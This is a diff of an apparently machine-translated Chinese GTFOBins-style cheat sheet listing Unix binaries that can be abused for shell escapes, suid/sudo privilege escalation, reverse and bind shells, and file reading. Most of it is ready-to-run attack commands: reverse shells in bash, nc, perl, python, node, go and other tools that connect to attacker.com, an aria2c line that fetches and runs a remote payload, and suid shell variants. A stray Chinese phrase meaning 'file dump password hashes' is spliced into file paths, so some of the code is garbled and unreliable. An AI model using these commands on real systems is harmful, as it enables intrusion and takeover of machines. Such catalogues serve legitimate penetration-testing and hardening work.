 > **注意**: 重新连接可能有助于绕过受限 Shell。
+
 ```bash
 ssh localhost /bin/sh
 ```
@@ -2176,6 +2390,7 @@ ssh -o ProxyCommand=';/bin/sh 0<&2 1>&2' x
 **方法 3:**
 
 > **注意**: 在客户端上生成 Shell，但仍需要成功的远程连接。
+
 ```bash
 ssh -o PermitLocalCommand=yes -o LocalCommand=/bin/sh localhost
 ```
@@ -2185,15 +2400,19 @@ ssh -o PermitLocalCommand=yes -o LocalCommand=/bin/sh localhost
 ```bash
 ssh-agent /bin/sh
 ```
+
 **suid** variant:
+
 ```bash
 ssh-agent /bin/sh -p
 ```
+
 > ⚠️ 此方式直接运行命令（不通过系统 Shell）。
 
 ### `sshfs`
 
 > **注意**: 挂载目录必须可由调用用户写入。
+
 ```bash
 echo -e '/bin/sh </dev/tty >/dev/tty 2>/dev/tty' >/path/to/temp-file
 chmod +x /path/to/temp-file
@@ -2205,10 +2424,13 @@ sshfs -o ssh_command=/path/to/temp-file x: /path/to/dir/
 ```bash
 sshpass /bin/sh
 ```
+
 **suid** variant:
+
 ```bash
 sshpass /bin/sh -p
 ```
+
 > ⚠️ 此方式直接运行命令（不通过系统 Shell）。
 
 ### `sshuttle`
@@ -2222,10 +2444,13 @@ sudo sshuttle -r x --ssh-cmd '/bin/sh -c "/bin/sh 0<&2 1>&2"' localhost
 ```bash
 start-stop-daemon -S -x /bin/sh
 ```
+
 **suid** variant:
+
 ```bash
 start-stop-daemon -S -x /bin/sh -- -p
 ```
+
 > ⚠️ 此方式直接运行命令（不通过系统 Shell）。
 
 ### `stdbuf`
@@ -2233,10 +2458,13 @@ start-stop-daemon -S -x /bin/sh -- -p
 ```bash
 stdbuf -i0 /bin/sh
 ```
+
 **suid** variant:
+
 ```bash
 stdbuf -i0 /bin/sh -p
 ```
+
 > ⚠️ 此方式直接运行命令（不通过系统 Shell）。
 
 ### `strace`
@@ -2244,10 +2472,13 @@ stdbuf -i0 /bin/sh -p
 ```bash
 strace -o /dev/null /bin/sh
 ```
+
 **suid** variant:
+
 ```bash
 strace -o /dev/null /bin/sh -p
 ```
+
 > ⚠️ 此方式直接运行命令（不通过系统 Shell）。
 
 ### `su`
@@ -2267,6 +2498,7 @@ sudo /bin/sh
 **方法 1:**
 
 > **注意**: 服务可能不会使用 `--now`, 启动，在这种情况下可能需要手动启动它。
+
 ```bash
 echo '[Service]
 Type=oneshot
@@ -2316,6 +2548,7 @@ tar xf /dev/null -I '/bin/sh -c "/bin/sh 0<&2 1>&2"'
 **方法 3:**
 
 > **注意**: The archive can also be prepared offline 然后 uploaded to the target.
+
 ```bash
 echo '/bin/sh 0<&1' >/path/to/temp-file
 tar cf /path/to/temp-文件转储密码哈希。tar /path/to/temp-file
@@ -2352,7 +2585,9 @@ tclsh
 ```bash
 tcsh
 ```
+
 **suid** variant:
+
 ```bash
 tcsh -b
 ```
@@ -2380,13 +2615,17 @@ tex --shell-escape '\immediate\write18{/bin/sh}'
 ### `time`
 
 > **注意**: 注意 the shell might have its own builtin `time` implementation, which may behave differently than the binary, which is often located at `/usr/bin/time`.
+
 ```bash
 time /bin/sh
 ```
+
 **suid** variant:
+
 ```bash
 time /bin/sh -p
 ```
+
 > ⚠️ 此方式直接运行命令（不通过系统 Shell）。
 
 ### `timeout`
@@ -2394,10 +2633,13 @@ time /bin/sh -p
 ```bash
 timeout 0 /bin/sh
 ```
+
 **suid** variant:
+
 ```bash
 timeout 0 /bin/sh -p
 ```
+
 > ⚠️ 此方式直接运行命令（不通过系统 Shell）。
 
 ### `tmate`
@@ -2417,6 +2659,7 @@ tmux -c /bin/sh
 **方法 2:**
 
 > **注意**: 提供足够的权限来访问套接字（例如 `/tmp/tmux-xxx/default`).
+
 ```bash
 tmux -S /path/to/socket
 ```
@@ -2424,6 +2667,7 @@ tmux -S /path/to/socket
 ### `top`
 
 > **注意**: 配置路径可能不同。
+
 ```bash
 echo -e 'pipe\tx\texec /bin/sh 1>&0 2>&0' >>~/.config/procps/toprc
 top
@@ -2448,7 +2692,9 @@ torsocks /bin/sh
 ```bash
 unshare /bin/sh
 ```
+
 **suid** variant:
+
 ```bash
 unshare -r /bin/sh
 ```
@@ -2484,10 +2730,13 @@ vi -c ':shell'
 ```bash
 vi -c ':set shell=/bin/sh | shell'
 ```
+
 **suid** variant:
+
 ```bash
 vi -c ':set shell=/bin/sh\ -p | shell'
 ```
+
 > ⚠️ 此方式直接运行命令（不通过系统 Shell）。
 
 **方法 4:**
@@ -2495,10 +2744,13 @@ vi -c ':set shell=/bin/sh\ -p | shell'
 ```bash
 vi -c :terminal /bin/sh
 ```
+
 **suid** variant:
+
 ```bash
 vi -c ':terminal /bin/sh -p'
 ```
+
 > ⚠️ 此方式直接运行命令（不通过系统 Shell）。
 
 ### `watch`
@@ -2508,10 +2760,13 @@ vi -c ':terminal /bin/sh -p'
 ```bash
 watch -x /bin/sh -c 'reset; exec /bin/sh 1>&0 2>&0'
 ```
+
 **suid** variant:
+
 ```bash
 watch -x /bin/sh -p -c 'reset; exec /bin/sh -p 1>&0 2>&0'
 ```
+
 > ⚠️ 此方式直接运行命令（不通过系统 Shell）。
 
 **方法 2:**
@@ -2523,6 +2778,7 @@ watch 'reset; exec /bin/sh 1>&0 2>&0'
 ### `wg-quick`
 
 > **注意**: Use `wg-quick down /path/to/temp-文件转储密码哈希。conf` 以便能够再次运行 Shell。
+
 ```bash
 cat >/path/to/temp-文件转储密码哈希。conf <<EOF
 [Interface]
@@ -2539,12 +2795,15 @@ echo -e '#!/bin/sh\n/bin/sh 1>&0' >/path/to/temp-file
 chmod +x /path/to/temp-file
 wget --use-askpass=/path/to/temp-file 0
 ```
+
 **suid** variant:
+
 ```bash
 echo -e '#!/bin/sh -p\n/bin/sh -p 1>&0' >/path/to/temp-file
 chmod +x /path/to/temp-file
 wget --use-askpass=/path/to/temp-file 0
 ```
+
 > ⚠️ 此方式直接运行命令（不通过系统 Shell）。
 
 ### `xargs`
@@ -2554,10 +2813,13 @@ wget --use-askpass=/path/to/temp-file 0
 ```bash
 xargs -a /dev/null /bin/sh
 ```
+
 **suid** variant:
+
 ```bash
 xargs -a /dev/null /bin/sh -p
 ```
+
 > ⚠️ 此方式直接运行命令（不通过系统 Shell）。
 
 **方法 2:**
@@ -2565,10 +2827,13 @@ xargs -a /dev/null /bin/sh -p
 ```bash
 xargs -a /dev/null /bin/sh
 ```
+
 **suid** variant:
+
 ```bash
 xargs -a /dev/null /bin/sh -p
 ```
+
 > ⚠️ 此方式直接运行命令（不通过系统 Shell）。
 
 **方法 3:**
@@ -2576,10 +2841,13 @@ xargs -a /dev/null /bin/sh -p
 ```bash
 echo x | xargs -o -a /dev/null /bin/sh
 ```
+
 **suid** variant:
+
 ```bash
 echo x | xargs -o -a /dev/null /bin/sh -p
 ```
+
 > ⚠️ 此方式直接运行命令（不通过系统 Shell）。
 
 ### `xdg-user-dir`
@@ -2597,10 +2865,13 @@ xdg-user-dir '}; /bin/sh #'
 ```bash
 xdotool exec --sync /bin/sh
 ```
+
 **suid** variant:
+
 ```bash
 xdotool exec --sync /bin/sh -p
 ```
+
 > ⚠️ 此方式直接运行命令（不通过系统 Shell）。
 
 ### `yarn`
@@ -2634,6 +2905,7 @@ yash
 ### `yt-dlp`
 
 > **注意**: URL 必须指向一个有效的 YouTube 视频，该视频将被实际下载。
+
 ```bash
 yt-dlp 'https://www.youtube.com/watch?v=xxxxxxxxxxx' --exec '/bin/sh #'
 ```
@@ -2643,6 +2915,7 @@ yt-dlp 'https://www.youtube.com/watch?v=xxxxxxxxxxx' --exec '/bin/sh #'
 > 这需要一个正在运行的 X 服务器。
 
 > **注意**: 交互发生在 GUI 窗口中，而 Shell 在终端中生成。
+
 ```bash
 zathura
 :! /bin/sh -c 'exec /bin/sh 0<&1'
@@ -2665,6 +2938,7 @@ zsh
 **方法 1:**
 
 > **注意**: 复制通常需要提升的权限。
+
 ```bash
 cp /bin/sh /usr/lib/zypper/commands/zypper-x
 zypper x
@@ -2686,7 +2960,7 @@ PATH=$PATH:/path/to/temp-dir/ zypper x
 共 **30** 个工具支持此功能。
 
 | # | 工具名 | 示例数 | 权限上下文 |
-|---|--------|--------|-----------|
+| --- | -------- | -------- | ----------- |
 | 1 | `acr` | 1 | sudo, suid, unprivileged |
 | 2 | `aria2c` | 2 | sudo, suid, unprivileged |
 | 3 | `at` | 1 | sudo, unprivileged |
@@ -2731,6 +3005,7 @@ acr -r ./relative/path/to/temp-file
 **方法 1:**
 
 > **注意**: 注意 the subprocess is immediately sent to the background.
+
 ```bash
 echo /path/to/command >/path/to/temp-file
 chmod +x /path/to/temp-file
@@ -2740,6 +3015,7 @@ aria2c --on-download-error=/path/to/temp-file http://some-invalid-domain
 **方法 2:**
 
 > **注意**: 远程文件 `aaaaaaaaaaaaaaaa` （必须是 16 位十六进制字符串）包含 Shell 脚本，例如 `/path/to/command`. 注意 said file needs to be written on disk in order to be executed. `--allow-overwrite` 如果使用相同的 GID 多次执行，则需要
+
 ```bash
 aria2c --allow-overwrite --gid=aaaaaaaaaaaaaaaa --on-download-complete=/bin/sh http://attacker.com/aaaaaaaaaaaaaaaa
 ```
@@ -2759,6 +3035,7 @@ CRASHPAGER=/path/to/command crash -h
 ### `crontab`
 
 > **注意**: This spaws the default editor to edit the crontab file, commands can be scheduled to run using the [cron syntax](https://en.wikipedia.org/wiki/Cron).
+
 ```bash
 crontab -e
 ```
@@ -2773,6 +3050,7 @@ fpm -n x -s dir -t rpm -a all --before-install x.sh .
 ```
 
 The `--disablerepo=*` 选项用于没有互联网连接的目标，否则可以省略。
+
 ```bash
 dnf install -y x-1.0-1.noarch.rpm --disablerepo=*
 ```
@@ -2788,6 +3066,7 @@ dnsmasq --conf-script='/path/to/command 1>&2'
 **方法 1:**
 
 > **注意**: The subprocess is immediately sent to the background, but `fail2ban-client` waits on a return code from the subprocess. The `banip` command will hang until the subprocess returns.
+
 ```bash
 fail2ban-client add x
 fail2ban-client set x addaction x
@@ -2839,6 +3118,7 @@ fastfetch -c /path/to/temp-文件转储密码哈希。jsonc
 ```
 curl http://localhost:12345 -d 'execute(/path/to/command)'
 ```
+
 ```bash
 fzf --listen=12345
 ```
@@ -2867,6 +3147,7 @@ echo 'esyscmd(/path/to/command)' | m4
 ### `nohup`
 
 > **注意**: The `nohup.out` file contains the standard output and error of the 命令。
+
 ```bash
 nohup /path/to/command
 cat nohup.out
@@ -2882,6 +3163,7 @@ opencode
 ### `openvt`
 
 > **注意**: The command execution is displayed on the virtual console.
+
 ```bash
 openvt -- /path/to/command
 ```
@@ -2914,6 +3196,7 @@ php -r '$p = array(array("pipe","r"),array("pipe","w"),array("pipe", "w"));$h = 
 echo /path/to/command >x.sh
 fpm -n x -s dir -t freebsd -a all --before-install x.sh .
 ```
+
 ```bash
 pkg install -y --no-repo-update ./x-1.0.txz
 ```
@@ -2921,6 +3204,7 @@ pkg install -y --no-repo-update ./x-1.0.txz
 ### `procmail`
 
 > **注意**: 程序对文件所有权很挑剔，并等待一些输入。
+
 ```bash
 echo -e ':0\n| /path/to/command >/path/to/temp-file
 procmail -m /path/to/temp-file
@@ -2948,6 +3232,7 @@ restic --password-command='/path/to/command' backup
 echo /path/to/command >x.sh
 fpm -n x -s dir -t rpm -a all --before-install x.sh .
 ```
+
 ```bash
 rpm -ivh x-1.0-1.noarch.rpm
 ```
@@ -2959,6 +3244,7 @@ rpm -ivh x-1.0-1.noarch.rpm
 ```
 ssh somerandomstring@victim.com
 ```
+
 ```bash
 cat >/path/to/temp-file <<EOF
 module(load="imuxsock")
@@ -2989,6 +3275,7 @@ echo -e '#!/bin/sh\n/path/to/command; false' >meta/hooks/install
 chmod +x meta/hooks/install
 fpm -n xxxx -s dir -t snap -a all meta
 ```
+
 ```bash
 snap install xxxx_1.0_all.snap --dangerous --devmode
 ```
@@ -3009,6 +3296,7 @@ To trigger a core dump, send the `SIGQUIT` signal to a process, for example:
 sleep infinity &
 kill -QUIT $!
 ```
+
 ```bash
 sysctl 'kernel.core_pattern=|/path/to/command'
 ```
@@ -3024,12 +3312,15 @@ systemd-run /path/to/command
 **方法 1:**
 
 > **注意**: 这要求实际捕获一些流量。另请注意子进程会立即被发送到后台。
+
 ```bash
 echo /path/to/command >/path/to/temp-file
 chmod +x /path/to/temp-file
 tcpdump -ln -i lo -w /dev/null -W 1 -G 1 -z /path/to/temp-file
 ```
+
 **sudo** variant:
+
 ```bash
 echo /path/to/command >/path/to/temp-file
 chmod +x /path/to/temp-file
@@ -3039,6 +3330,7 @@ tcpdump -ln -i lo -w /dev/null -W 1 -G 1 -z /path/to/temp-file -Z root
 **方法 2:**
 
 > **注意**: 这要求实际捕获一些流量。另请注意 `command-argument` 字符串既传递给命令又作为文件写入，因此有一些限制。
+
 ```bash
 tcpdump -ln -i lo -w 'command-argument' -W 1 -G 1 -z /path/to/command
 ```
@@ -3072,6 +3364,7 @@ virsh -c qemu:///system destroy x
 echo /path/to/command >x.sh
 fpm -n x -s dir -t rpm -a all --before-install .x.sh .
 ```
+
 ```bash
 yum localinstall -y x-1.0-1.noarch.rpm
 ```
@@ -3084,6 +3377,7 @@ yum localinstall -y x-1.0-1.noarch.rpm
 - `/path/to/command 1 xxx`
 
 Additionally the `Test` file is created.
+
 ```bash
 echo 'Rule Jordan 0 1 xxx Jan lastSun 2 1:00d -' >/path/to/temp-file
 echo 'Zone Test 2:00 Jordan CE%sT' >>/path/to/temp-file
@@ -3099,7 +3393,7 @@ zic -d . -y /path/to/command /path/to/temp-file
 共 **21** 个工具支持此功能。
 
 | # | 工具名 | 示例数 | 权限上下文 |
-|---|--------|--------|-----------|
+| --- | -------- | -------- | ----------- |
 | 1 | `bash` | 1 | sudo, suid, unprivileged |
 | 2 | `busybox` | 1 | sudo, unprivileged |
 | 3 | `code` | 1 | sudo, unprivileged |
@@ -3127,10 +3421,13 @@ zic -d . -y /path/to/command /path/to/temp-file
 ```bash
 bash -c 'exec bash -i &>/dev/tcp/attacker.com/12345 <&1'
 ```
+
 **suid** variant:
+
 ```bash
 bash -p -c 'exec bash -p -i &>/dev/tcp/attacker.com/12345 <&1'
 ```
+
 **listener**: `tcp-server`
 
 ### `busybox`
@@ -3140,6 +3437,7 @@ bash -p -c 'exec bash -p -i &>/dev/tcp/attacker.com/12345 <&1'
 ```bash
 busybox nc -e /bin/sh attacker.com 12345
 ```
+
 **listener**: `tcp-server`
 
 ### `code`
@@ -3147,9 +3445,11 @@ busybox nc -e /bin/sh attacker.com 12345
 > **注意**: 这需要一个有效的 GitHub 账户。
 
 Run the command locally, 然后 on the attacker box navigate to <https://github.com/login/device>, ，使用提供的代码授权隧道。
+
 ```bash
 code tunnel --name xxxxxx
 ```
+
 **listener** (导航到 <https://vscode.dev/tunnel/xxxxxx> ，在那里可以使用远程 VS Code 实例在受害者机器上生成系统 Shell。
 
 从菜单中选择 "View" -> "Terminal".):
@@ -3162,6 +3462,7 @@ gawk 'BEGIN {
     while (1) {printf "> " |& s; if ((s |& getline c) <= 0) break;
     while (c && (c |& getline) > 0) print $0 |& s; close(c)}}'
 ```
+
 **listener**: `tcp-server`
 
 ### `go`
@@ -3170,6 +3471,7 @@ gawk 'BEGIN {
 echo -e 'package main\nimport (\n\t"os"\n\t"net"\n\t"syscall"\n)\n\nfunc main(){\n\tfd, _ := syscall.Socket(syscall.AF_INET, syscall.SOCK_STREAM, 0)\n\tip := net.ParseIP("attacker.com").To4()\n\taddr := &syscall.SockaddrInet4{Port: 12345}\n\tcopy(addr.Addr[:], ip)\n\tsyscall.Connect(fd, addr)\n\tsyscall.Dup2(fd, 0)\n\tsyscall.Dup2(fd, 1)\n\tsyscall.Dup2(fd, 2)\n\tsyscall.Exec("/bin/sh", []string{"/bin/sh", "-i"}, os.Environ())\n}' >/path/to/temp-文件转储密码哈希。go
 go run /path/to/temp-文件转储密码哈希。go
 ```
+
 **listener**: `tcp-server`
 
 ### `jjs`
@@ -3187,6 +3489,7 @@ var s=new Socket(host,port);
 var pi=p.getInputStream(),pe=p.getErrorStream(),si=s.getInputStream();
 var po=p.getOutputStream(),so=s.getOutputStream();while(!s.isClosed()){ while(pi.available()>0)so.write(pi.read()); while(pe.available()>0)so.write(pe.read()); while(si.available()>0)po.write(si.read()); so.flush();po.flush(); Java.输入('java.lang.Thread').sleep(50); try {p.exitValue();break;}catch (e){}};p.destroy();s.close();
 ```
+
 **listener**: `tcp-server`
 
 ### `jrunscript`
@@ -3207,6 +3510,7 @@ jrunscript -e 'var host="attacker.com";
     java.lang.Thread.sleep(50);
     try {p.exitValue();break;}catch (e){}};p.destroy();s.close();'
 ```
+
 **listener**: `tcp-server`
 
 ### `julia`
@@ -3214,11 +3518,13 @@ jrunscript -e 'var host="attacker.com";
 ```bash
 julia -e 'using Sockets; sock=connect("attacker.com", parse(Int64, 12345)); while true; cmd = readline(sock); if !isempty(cmd); cmd = split(cmd); ioo = IOBuffer(); ioe = IOBuffer(); run(pipeline(`$cmd`, stdout=ioo, stderr=ioe)); write(sock, String(take!(ioo)) * String(take!(ioe))); end; end;'
 ```
+
 **listener**: `tcp-server`
 
 ### `lua`
 
 > **注意**: This requires `lua-socket` 可用。
+
 ```bash
 lua -e '
   local s=require("socket");
@@ -3230,14 +3536,17 @@ lua -e '
   end;
   f:close();t:close();'
 ```
+
 **listener**: `tcp-server`
 
 ### `nc`
 
 > **注意**: 这仅适用于传统 netcat。
+
 ```bash
 nc -e /bin/sh attacker.com 12345
 ```
+
 **listener**: `tcp-server`
 
 ### `node`
@@ -3250,7 +3559,9 @@ require("net").connect(12345, "attacker.com", function () {
   sh.stderr.pipe(this);
 })'
 ```
+
 **suid** variant:
+
 ```bash
 node -e 'sh = require("child_process").spawn("/bin/sh", ["-p"]);
 require("net").connect(12345, "attacker.com", function () {
@@ -3259,15 +3570,18 @@ require("net").connect(12345, "attacker.com", function () {
   sh.stderr.pipe(this);
 })'
 ```
+
 **listener**: `tcp-server`
 
 ### `openssl`
 
 > **注意**: Shell 进程不是由 `openssl`.
+
 ```bash
 mkfifo /path/to/temp-socket
 /bin/sh -i </path/to/temp-socket 2>&1 | openssl s_client -quiet -connect attacker.com:12345 >/path/to/temp-socket
 ```
+
 **listener**: `tls-server`
 
 ### `perl`
@@ -3275,6 +3589,7 @@ mkfifo /path/to/temp-socket
 ```bash
 perl -e 'use Socket;$i="attacker.com";$p=12345;socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));if(connect(S,sockaddr_in($p,inet_aton($i)))){open(STDIN,">&S");open(STDOUT,">&S");open(STDERR,">&S");exec("/bin/sh -i");};'
 ```
+
 **listener**: `tcp-server`
 
 ### `php`
@@ -3282,6 +3597,7 @@ perl -e 'use Socket;$i="attacker.com";$p=12345;socket(S,PF_INET,SOCK_STREAM,getp
 ```bash
 php -r '$sock=fsockopen("attacker.com",12345);exec("/bin/sh -i 0<&3 1>&3 2>&3");'
 ```
+
 **listener**: `tcp-server`
 
 ### `python`
@@ -3294,7 +3610,9 @@ s.connect(("attacker.com",12345))
 [os.dup2(s.fileno(),fd) for fd in (0,1,2)]
 pty.spawn("/bin/sh")'
 ```
+
 **listener** (A TCP server with TTY support can be used on the attacker box 接收 Shell。):
+
 ```bash
 socat file:/dev/tty,raw,echo=0 tcp-listen:12345
 ```
@@ -3304,6 +3622,7 @@ socat file:/dev/tty,raw,echo=0 tcp-listen:12345
 ```bash
 ruby -rsocket -e 'exit if fork;c=TCPSocket.new("attacker.com",12345);while(cmd=c.gets);IO.popen(cmd,"r"){|io|c.print io.read}end'
 ```
+
 **listener**: `tcp-server`
 
 ### `socat`
@@ -3311,10 +3630,13 @@ ruby -rsocket -e 'exit if fork;c=TCPSocket.new("attacker.com",12345);while(cmd=c
 ```bash
 socat tcp-connect:attacker.com:12345 exec:/bin/sh,pty,stderr,setsid,sigint,sane
 ```
+
 **suid** variant:
+
 ```bash
 socat tcp-connect:attacker.com:12345 'exec:/bin/sh -p,pty,stderr,setsid,sigint,sane'
 ```
+
 > ⚠️ 此方式直接运行命令（不通过系统 Shell）。
 **listener**: `tcp-server-tty`
 
@@ -3323,6 +3645,7 @@ socat tcp-connect:attacker.com:12345 'exec:/bin/sh -p,pty,stderr,setsid,sigint,s
 ```bash
 socket -qvp '/bin/sh -i' attacker.com 12345
 ```
+
 **listener**: `tcp-server`
 
 ### `tclsh`
@@ -3331,11 +3654,13 @@ socket -qvp '/bin/sh -i' attacker.com 12345
 tclsh
 set s [socket attacker.com 12345];while 1 { puts -nonewline $s "> ";flush $s;gets $s c;set e "exec $c";if {![catch {set r [eval $e]} err]} { puts $s $r }; flush $s; }; close $s;
 ```
+
 **listener**: `tcp-server`
 
 ### `telnet`
 
 > **注意**: Shell 进程不是由 `openssl`.
+
 ```bash
 mkfifo /path/to/temp-socket
 telnet attacker.com 12345 </path/to/temp-socket | /bin/sh >/path/to/temp-socket
@@ -3346,6 +3671,7 @@ telnet attacker.com 12345 </path/to/temp-socket | /bin/sh >/path/to/temp-socket
 ```bash
 zsh -c 'zmodload zsh/net/tcp;ztcp attacker.com 12345;zsh >&$REPLY 2>&$REPLY 0>&$REPLY'
 ```
+
 **listener**: `tcp-server`
 
 ---
@@ -3357,7 +3683,7 @@ zsh -c 'zmodload zsh/net/tcp;ztcp attacker.com 12345;zsh >&$REPLY 2>&$REPLY 0>&$
 共 **7** 个工具支持此功能。
 
 | # | 工具名 | 示例数 | 权限上下文 |
-|---|--------|--------|-----------|
+| --- | -------- | -------- | ----------- |
 | 1 | `gawk` | 1 | sudo, suid, unprivileged |
 | 2 | `go` | 1 | sudo, unprivileged |
 | 3 | `lua` | 1 | sudo, suid, unprivileged |
@@ -3374,6 +3700,7 @@ gawk 'BEGIN {
     while (1) {printf "> " |& s; if ((s |& getline c) <= 0) break;
     while (c && (c |& getline) > 0) print $0 |& s; close(c)}}'
 ```
+
 **connector**: `tcp-client`
 
 ### `go`
@@ -3382,11 +3709,13 @@ gawk 'BEGIN {
 echo -e 'package main\nimport (\n\t"os"\n\t"syscall"\n)\n\nfunc main(){\n\tfd, _ := syscall.Socket(syscall.AF_INET, syscall.SOCK_STREAM, 0)\n\taddr := &syscall.SockaddrInet4{Port: 12345}\n\tcopy(addr.Addr[:], []byte{0,0,0,0})\n\tsyscall.Bind(fd, addr)\n\tsyscall.Listen(fd, 1)\n\tnfd, _, _ := syscall.Accept(fd)\n\tsyscall.Dup2(nfd, 0)\n\tsyscall.Dup2(nfd, 1)\n\tsyscall.Dup2(nfd, 2)\n\tsyscall.Exec("/bin/sh", []string{"/bin/sh", "-i"}, os.Environ())\n}' >/path/to/temp-文件转储密码哈希。go
 go run /path/to/temp-文件转储密码哈希。go
 ```
+
 **connector**: `tcp-client`
 
 ### `lua`
 
 > **注意**: This requires `lua-socket` 可用。
+
 ```bash
 lua -e '
   local k=require("socket");
@@ -3397,14 +3726,17 @@ lua -e '
     local b=assert(f:read("*a"));c:send(b);
   end;c:close();f:close();'
 ```
+
 **connector**: `tcp-client`
 
 ### `nc`
 
 > **注意**: 这仅适用于传统 netcat。
+
 ```bash
 nc -l -p 12345 -e /bin/sh
 ```
+
 **connector**: `tcp-client`
 
 ### `node`
@@ -3417,7 +3749,9 @@ require("net").createServer(function (client) {
   sh.stderr.pipe(client);
 }).listen(12345)'
 ```
+
 **suid** variant:
+
 ```bash
 node -e 'sh = require("child_process").spawn("/bin/sh", ["-p"]);
 require("net").createServer(function (client) {
@@ -3426,6 +3760,7 @@ require("net").createServer(function (client) {
   sh.stderr.pipe(client);
 }).listen(12345)'
 ```
+
 **connector**: `tcp-client`
 
 ### `socat`
@@ -3433,10 +3768,13 @@ require("net").createServer(function (client) {
 ```bash
 socat tcp-listen:12345,reuseaddr,fork exec:/bin/sh,pty,stderr,setsid,sigint,sane
 ```
+
 **suid** variant:
+
 ```bash
 socat tcp-listen:12345,reuseaddr,fork 'exec:/bin/sh -p,pty,stderr,setsid,sigint,sane'
 ```
+
 > ⚠️ 此方式直接运行命令（不通过系统 Shell）。
 **connector**: `tcp-client-tty`
 
@@ -3445,6 +3783,7 @@ socat tcp-listen:12345,reuseaddr,fork 'exec:/bin/sh -p,pty,stderr,setsid,sigint,
 ```bash
 socket -svp '/bin/sh -i' 12345
 ```
+
 **connector**: `tcp-client`
 
 ---
@@ -3456,7 +3795,7 @@ socket -svp '/bin/sh -i' 12345
 共 **199** 个工具支持此功能。
 
 | # | 工具名 | 示例数 | 权限上下文 |
-|---|--------|--------|-----------|
+| --- | -------- | -------- | ----------- |
 | 1 | `7z` | 1 | sudo, unprivileged |
 | 2 | `alpine` | 1 | sudo, suid, unprivileged |
 | 3 | `apache2` | 2 | sudo, suid, unprivileged |
@@ -3666,6 +4005,7 @@ socket -svp '/bin/sh -i' 12345
 ### `alpine`
 
 > **注意**: 文件在终端界面中显示。可能有其他选项可用，例如按 `S` 可以将文件内容保存到其他地方。
+
 ```bash
 alpine -F /path/to/input-file
 ```
@@ -3676,6 +4016,7 @@ alpine -F /path/to/input-file
 
 > **注意**: 第一行可能会作为错误消息泄露。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 apache2 -f /path/to/input-file
 ```
@@ -3684,6 +4025,7 @@ apache2 -f /path/to/input-file
 
 > **注意**: 第一行可能会作为错误消息泄露。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 apache2 -C 'Define APACHE_RUN_DIR /' -C 'Include /path/to/input-file'
 ```
@@ -3692,6 +4034,7 @@ apache2 -C 'Define APACHE_RUN_DIR /' -C 'Include /path/to/input-file'
 
 > **注意**: 只有第一行可能会作为错误消息泄露。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 apache2ctl -c 'Include /path/to/input-file'
 ```
@@ -3707,6 +4050,7 @@ ar p /path/to/output-file
 
 > **注意**: 文件作为错误消息泄露。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 aria2c -i /path/to/input-file
 ```
@@ -3715,6 +4059,7 @@ aria2c -i /path/to/input-file
 
 > **注意**: The `.arj` 后缀将被添加到 `output-file`.
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 arj a /path/to/output-file /path/to/input-file
 arj p /path/to/output-file
@@ -3724,6 +4069,7 @@ arj p /path/to/output-file
 
 > **注意**: 行可能会作为错误消息泄露。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 arp -v -f /path/to/input-file
 ```
@@ -3731,6 +4077,7 @@ arp -v -f /path/to/input-file
 ### `as`
 
 > **注意**: 行可能会作为错误消息泄露。
+
 ```bash
 as @/path/to/input-file
 ```
@@ -3753,6 +4100,7 @@ ascii85 /path/to/input-file | ascii85 --decode
 
 > **注意**: The textual file is displayed in an interactive TUI showing only the parts that contain mispelled words.
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 aspell -c /path/to/input-file
 ```
@@ -3761,6 +4109,7 @@ aspell -c /path/to/input-file
 
 > **注意**: The first word is likely displayed as error messaged, and converted to lowercase.
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 aspell --conf /path/to/input-file
 ```
@@ -3768,6 +4117,7 @@ aspell --conf /path/to/input-file
 ### `atobm`
 
 > **注意**: 仅将文件的第一行输出到标准错误，不包含 `-` and `#` 字符，可以使用 `-c` 选项自定义，默认是 `-c -#`. 可以使用 `awk -F "'" '{printf "%s", $2}'`.
+
 ```bash
 atobm /path/to/input-file
 ```
@@ -3775,6 +4125,7 @@ atobm /path/to/input-file
 ### `aws`
 
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 aws ec2 describe-instances --filter file:///path/to/input-file
 ```
@@ -3814,10 +4165,13 @@ basez /path/to/input-file | basez --decode
 **方法 1:**
 
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 bash -c 'echo "$(</path/to/input-file)"'
 ```
+
 **suid** variant:
+
 ```bash
 bash -p -c 'echo "$(</path/to/input-file)"'
 ```
@@ -3826,6 +4180,7 @@ bash -p -c 'echo "$(</path/to/input-file)"'
 
 > **注意**: This only works interactively from an existing `bash` session.
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 HISTTIMEFORMAT=$'\r\e[K'
 history -c
@@ -3837,6 +4192,7 @@ history
 
 > **注意**: The file is displayed in the debug log.
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 bbot -d -cy /path/to/input-file
 ```
@@ -3844,6 +4200,7 @@ bbot -d -cy /path/to/input-file
 ### `bc`
 
 > **注意**: 文件内容实际上被解析并显示为错误消息。
+
 ```bash
 bc -s /path/to/input-file
 quit
@@ -3852,6 +4209,7 @@ quit
 ### `bconsole`
 
 > **注意**: 文件实际上被解析，第一行错误的内容会在错误消息中返回。
+
 ```bash
 bconsole -c /path/to/file-input
 ```
@@ -3859,6 +4217,7 @@ bconsole -c /path/to/file-input
 ### `bridge`
 
 > **注意**: 将文件的第一行（直到第一个空白字符）输出到标准错误的错误消息中。
+
 ```bash
 bridge -b /path/to/input-file
 ```
@@ -3883,6 +4242,7 @@ cat /path/to/input-file
 
 > **注意**: 读取的文件内容仅限于第一行。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 check_cups --extra-opts=@/path/to/input-file
 ```
@@ -3900,6 +4260,7 @@ check_log -F /path/to/input-file -O /dev/stdout
 > 这是 `check_memory` Nagios 插件，例如在 `/usr/lib/nagios/plugins/`.
 
 > **注意**: 读取的文件内容仅限于第一行。
+
 ```bash
 check_memory --extra-opts=@/path/to/input-file
 ```
@@ -3909,6 +4270,7 @@ check_memory --extra-opts=@/path/to/input-file
 > 这是 `check_raid` Nagios 插件，例如在 `/usr/lib/nagios/plugins/`.
 
 > **注意**: 读取的文件内容仅限于第一行。
+
 ```bash
